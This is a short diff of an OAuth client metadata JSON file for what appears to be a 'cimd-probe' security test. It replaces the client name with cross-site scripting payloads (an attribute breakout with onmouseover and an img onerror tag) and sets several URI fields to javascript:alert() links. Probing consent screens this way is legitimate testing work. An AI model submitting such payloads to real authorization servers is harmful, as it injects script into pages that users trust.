@@ -1,6 +1,6 @@
 {
   "client_id": "https://collins3560.github.io/cimd-probe/client.json",
-  "client_name": "eni-cimd-probe",
+  "client_name": "eni\"onmouseover=\"alert(1)\"><img src=x onerror=alert(2)><bdi>X",
   "redirect_uris": [
     "http://127.0.0.1:8765/cb"
   ],
@@ -12,5 +12,9 @@
     "code"
   ],
   "token_endpoint_auth_method": "none",
-  "scope": "mcp read"
+  "scope": "mcp read",
+  "client_uri": "javascript:alert(3)",
+  "logo_uri": "https://collins3560.github.io/cimd-probe/logo.png",
+  "policy_uri": "javascript:alert(4)",
+  "tos_uri": "javascript:alert(5)"
 }
